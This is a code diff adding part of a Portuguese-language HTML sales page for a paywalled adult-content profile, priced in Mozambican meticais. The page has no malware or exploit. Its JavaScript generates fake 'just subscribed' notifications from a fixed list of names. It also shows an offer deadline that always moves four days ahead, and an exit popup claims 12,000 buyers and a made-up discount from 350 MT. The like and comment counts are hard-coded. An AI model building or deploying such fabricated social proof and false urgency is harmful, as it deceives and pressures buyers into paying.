+        <div style="text-align: center; margin-top: 10px; font-size: 13px; color: #fff; font-weight: 600; background: rgba(0, 243, 255, 0.07); padding: 10px; border-radius: 10px; border: 1px solid rgba(0, 243, 255, 0.25);">
+          <i class="fas fa-video" style="color: #00f3ff; font-size: 16px;"></i> Faço vídeo chamada a qualquer momento após acessar o pacote.
+        </div>
+      </div>
+    </section>
+
+    <!-- Tabs Content -->
+    <div class="content-toggle">
+      <button class="toggle-btn"><span class="count">502</span> Posts</button>
+      <button class="toggle-btn active"><span class="count">148</span> Videos</button>
+      <button class="toggle-btn"><span class="count">354</span> Fotos</button>
+    </div>
+
+    <!-- Feed Gallery -->
+    <section class="feed-grid">
+
+      <!-- Card 1 -->
+      <article class="feed-card">
+        <div class="feed-header">
+          <img class="feed-avatar" src="images/PERFIL.jpg">
+          <div>
+            <div class="feed-name">Aquira Morena</div>
+            <div class="feed-handle">@aquiramorena • há 2 horas</div>
+          </div>
+        </div>
+        <div class="feed-media">
+          <video src="media/VIDEO%201.mp4" autoplay="" loop="" muted="" playsinline=""></video>
+          <div class="lock-bubble"><i class="fas fa-lock"></i></div>
+        </div>
+        <div class="feed-footer">
+          <div class="feed-actions" style="font-size: 15px; align-items: center; gap: 15px;">
+            <span style="display: flex; gap: 5px; align-items: center; cursor: pointer;"><i class="far fa-heart" style="font-size: 20px;"></i> 15.4K</span>
+            <span style="display: flex; gap: 5px; align-items: center; cursor: pointer;"><i class="far fa-comment" style="font-size: 20px;"></i> 842</span>
+          </div>
+          <i class="far fa-bookmark" style="font-size: 20px;"></i>
+        </div>
+      </article>
+
+      <!-- Card 2 -->
+      <article class="feed-card">
+        <div class="feed-header">
+          <img class="feed-avatar" src="images/PERFIL.jpg">
+          <div>
+            <div class="feed-name">Aquira Morena</div>
+            <div class="feed-handle">@aquiramorena • há 4 horas</div>
+          </div>
+        </div>
+        <div class="feed-media">
+          <img src="images/IMG%202.png" alt="Blurred content">
+          <div class="lock-bubble"><i class="fas fa-lock"></i></div>
+        </div>
+        <div class="feed-footer">
+          <div class="feed-actions" style="font-size: 15px; align-items: center; gap: 15px;">
+            <span style="display: flex; gap: 5px; align-items: center; cursor: pointer;"><i class="far fa-heart" style="font-size: 20px;"></i> 12.1K</span>
+            <span style="display: flex; gap: 5px; align-items: center; cursor: pointer;"><i class="far fa-comment" style="font-size: 20px;"></i> 631</span>
+          </div>
+          <i class="far fa-bookmark" style="font-size: 20px;"></i>
+        </div>
+      </article>
+
+      <!-- Card 3 -->
+      <article class="feed-card">
+        <div class="feed-header">
+          <img class="feed-avatar" src="images/PERFIL.jpg">
+          <div>
+            <div class="feed-name">Aquira Morena</div>
+            <div class="feed-handle">@aquiramorena • há 1 dia</div>
+          </div>
+        </div>
+        <div class="feed-media">
+          <video src="media/VIDEO%202.mp4" autoplay="" loop="" muted="" playsinline=""></video>
+          <div class="lock-bubble"><i class="fas fa-lock"></i></div>
+        </div>
+        <div class="feed-footer">
+          <div class="feed-actions" style="font-size: 15px; align-items: center; gap: 15px;">
+            <span style="display: flex; gap: 5px; align-items: center; cursor: pointer;"><i class="far fa-heart" style="font-size: 20px;"></i> 24.8K</span>
+            <span style="display: flex; gap: 5px; align-items: center; cursor: pointer;"><i class="far fa-comment" style="font-size: 20px;"></i> 1.2K</span>
+          </div>
+          <i class="far fa-bookmark" style="font-size: 20px;"></i>
+        </div>
+      </article>
+
+      <!-- Card 4 -->
+      <article class="feed-card">
+        <div class="feed-header">
+          <img class="feed-avatar" src="images/PERFIL.jpg">
+          <div>
+            <div class="feed-name">Aquira Morena</div>
+            <div class="feed-handle">@aquiramorena • há 2 dias</div>
+          </div>
+        </div>
+        <div class="feed-media">
+          <img src="images/IMG%201.png" alt="Blurred content">
+          <div class="lock-bubble"><i class="fas fa-lock"></i></div>
+        </div>
+        <div class="feed-footer">
+          <div class="feed-actions" style="font-size: 15px; align-items: center; gap: 15px;">
+            <span style="display: flex; gap: 5px; align-items: center; cursor: pointer;"><i class="far fa-heart" style="font-size: 20px;"></i> 32.5K</span>
+            <span style="display: flex; gap: 5px; align-items: center; cursor: pointer;"><i class="far fa-comment" style="font-size: 20px;"></i> 2.1K</span>
+          </div>
+          <i class="far fa-bookmark" style="font-size: 20px;"></i>
+        </div>
+      </article>
+
+    </section>
+
+    <!-- FAQ -->
+    <div class="faq-container">
+      <h2 class="faq-titulo">Perguntas Frequentes</h2>
+      <div class="faq-list">
+
+        <div class="faq-item">
+          <button class="faq-question">É sigiloso? Vai aparecer na fatura? <i class="fas fa-plus"></i></button>
+          <div class="faq-answer"><br>Sim, é 100% sigiloso. A cobrança é discreta e seus dados permanecem criptografados
+            em nossos servidores.</div>
+        </div>
+
+        <div class="faq-item">
+          <button class="faq-question">Quando tenho acesso ao conteúdo? <i class="fas fa-plus"></i></button>
+          <div class="faq-answer"><br>O acesso é imediato! Assim que o pagamento via m-pesa ou e-mola for confirmado, o sistema
+            libera a galeria e você recebe o acesso por e-mail.</div>
+        </div>
+
+      </div>
+    </div>
+
+    <!-- Footer CTA -->
+    <div class="footer-cta">
+      <a href="https://pay.zenofy.io/p/6a1bcb3a034403a92347c706" class="plan-primary utmify-buy-btn" style="width: 100%; text-decoration: none;">
+        <span class="plan-title">Ver tudo agora</span>
+        <span class="plan-price">199 MT</span>
+      </a>
+    </div>
+
+    <div class="footer-legal-links">
+      <a href="#">Termos de Uso</a> • <a href="#">Política de Privacidade</a>
+    </div>
+
+  </main>
+
+  <!-- Notification Container -->
+  <div id="notification-container"></div>
+
+  <!-- Exit-Intent Popup -->
+  <div id="exit-popup-overlay" style="display:none;">
+    <div id="exit-popup">
+      <button id="exit-popup-close" aria-label="Fechar">✕</button>
+
+      <div class="exit-popup-badge">⚠️ ESPERA!</div>
+
+      <div class="exit-popup-avatar-wrap">
+        <img src="images/PERFIL.jpg" class="exit-popup-avatar" alt="Aquira Morena">
+        <span class="exit-popup-online"></span>
+      </div>
+
+      <h2 class="exit-popup-title">Você vai perder acesso<br>ao meu conteúdo exclusivo?</h2>
+
+      <p class="exit-popup-sub">
+        Mais de <strong>12.000 homens</strong> já desbloquearam e não se arrependeram.<br>
+        Meus vídeos mais íntimos estão te esperando — por apenas:
+      </p>
+
+      <div class="exit-popup-price-box">
+        <span class="exit-popup-old">Valor normal: 350 MT</span>
+        <span class="exit-popup-price">199 <small>MT</small></span>
+        <span class="exit-popup-label">Acesso completo · Imediato · Sigiloso</span>
+      </div>
+
+      <a href="https://pay.zenofy.io/p/6a1bcb3a034403a92347c706" class="exit-popup-btn">
+        🔓 Quero ver tudo por 199 MT
+      </a>
+
+      <button id="exit-popup-dismiss">Não, prefiro perder o acesso</button>
+    </div>
+  </div>
+
+  <!-- Scripts -->
+  <script>
+    // Age Verification Logic
+    document.getElementById('btn-yes').addEventListener('click', () => {
+      document.getElementById('age-verification').style.display = 'none';
+    });
+    document.getElementById('btn-no').addEventListener('click', () => {
+      window.location.href = 'https://google.com';
+    });
+
+    // Data Dinâmica no Top Bar
+    function updateDate() {
+      const today = new Date();
+      today.setDate(today.getDate() + 4); // oferta válida sempre 4 dias à frente
+      const dd = String(today.getDate()).padStart(2, '0');
+      const mm = String(today.getMonth() + 1).padStart(2, '0');
+      document.getElementById('privacy-logo').innerText = `OFERTA VÁLIDA ATÉ: ${dd}/${mm}/${today.getFullYear()}`;
+    }
+    updateDate();
+
+    // Toggle da Bio
+    const bioToggle = document.getElementById('bioToggle');
+    const bioText = document.getElementById('bioText');
+    bioToggle.addEventListener('click', () => {
+      bioText.classList.toggle('expanded');
+      if (bioText.classList.contains('expanded')) {
+        bioToggle.innerHTML = 'Mostrar menos <i class="fas fa-chevron-up"></i>';
+      } else {
+        bioToggle.innerHTML = 'Mostrar mais <i class="fas fa-chevron-down"></i>';
+      }
+    });
+
+    // Toggle FAQ
+    const faqQuestions = document.querySelectorAll('.faq-question');
+    faqQuestions.forEach(q => {
+      q.addEventListener('click', () => {
+        const item = q.parentElement;
+        item.classList.toggle('active');
+        const icon = q.querySelector('i');
+        if (item.classList.contains('active')) {
+          icon.classList.remove('fa-plus');
+          icon.classList.add('fa-minus');
+        } else {
+          icon.classList.remove('fa-minus');
+          icon.classList.add('fa-plus');
+        }
+      });
+    });
+
+    // Futuristic Notification System
+    const names = ["Lucas Almeida", "Carlos Souza", "Fernando Gomes", "Rafael Silva", "Bruna Mendes"];
+    const plans = ["15 Dias"];
+
+    function createToast() {
+      const container = document.getElementById('notification-container');
+      if (container.children.length > 0) return;
+
+      const name = names[Math.floor(Math.random() * names.length)];
+      const plan = plans[Math.floor(Math.random() * plans.length)];
+
+      const toast = document.createElement('div');
+      toast.className = 'futuristic-toast';
+      toast.innerHTML = `
+        <div class="toast-icon"></div>
+        <div class="toast-content">
+          <strong>${name}</strong> assinou o plano <span class="toast-plan">${plan}</span>
+          <div style="font-size: 11px; opacity: 0.7; margin-top: 3px;">agora mesmo</div>
+        </div>
+      `;
+
+      container.appendChild(toast);
+
+      setTimeout(() => { toast.style.transform = 'translateX(0)'; }, 100);
+
+      setTimeout(() => {
+        toast.style.transform = 'translateX(120%)';
+        setTimeout(() => { toast.remove(); }, 400);
+      }, 3500);
+    }
+
+    setInterval(() => {
+      if (Math.random() > 0.4) createToast();
+    }, 12000);
+
+    // ===== EXIT-INTENT POPUP =====
+    (function () {
+      let popupShown = false;
+
+      function showExitPopup() {
+        if (popupShown) return;
+        popupShown = true;
+        document.getElementById('exit-popup-overlay').style.display = 'flex';
+      }
+
+      function hideExitPopup() {
+        document.getElementById('exit-popup-overlay').style.display = 'none';
+      }
+
+      // Desktop: mouse leaves toward top of page
+      document.addEventListener('mouseleave', function (e) {
+        if (e.clientY <= 5) showExitPopup();
+      });
+
+      // Mobile: detect fast upward scroll (back-gesture / exit intent)
+      let lastScrollY = window.scrollY;
+      let lastScrollTime = Date.now();
+      window.addEventListener('scroll', function () {
+        const now = Date.now();
+        const delta = lastScrollY - window.scrollY; // positive = scrolling up
+        const timeDiff = now - lastScrollTime;
+        const speed = delta / (timeDiff || 1); // px/ms
+
+        // Fast upward scroll near the top = exit intent on mobile
+        if (delta > 0 && speed > 1.5 && window.scrollY < 120) {
+          showExitPopup();
+        }
+
+        lastScrollY = window.scrollY;
+        lastScrollTime = now;
+      }, { passive: true });
+
+      // Close buttons
+      document.getElementById('exit-popup-close').addEventListener('click', hideExitPopup);
+      document.getElementById('exit-popup-dismiss').addEventListener('click', hideExitPopup);
+      document.getElementById('exit-popup-overlay').addEventListener('click', function (e) {
+        if (e.target === this) hideExitPopup();
+      });
+    })();
+    // ===== END EXIT-INTENT POPUP =====
+
+  </script>
+
+
+
+</body></html>
